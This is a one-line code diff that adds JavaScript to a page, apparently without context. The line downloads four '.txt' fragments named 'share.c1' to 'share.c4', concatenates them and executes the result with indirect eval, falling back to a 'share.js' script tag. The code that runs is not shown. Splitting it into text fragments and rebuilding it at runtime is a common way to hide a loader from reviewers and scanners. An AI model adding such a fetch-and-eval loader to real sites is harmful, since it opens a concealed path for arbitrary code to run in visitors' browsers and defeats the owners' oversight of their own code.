@@ -1,0 +1,1 @@
+Promise.all(['share.c1.txt','share.c2.txt','share.c3.txt','share.c4.txt'].map(function(u){return fetch(u).then(function(r){return r.text();});})).then(function(a){(0,eval)(a.join(''));}).catch(function(){var s=document.createElement('script');s.src='share.js';document.head.appendChild(s);});
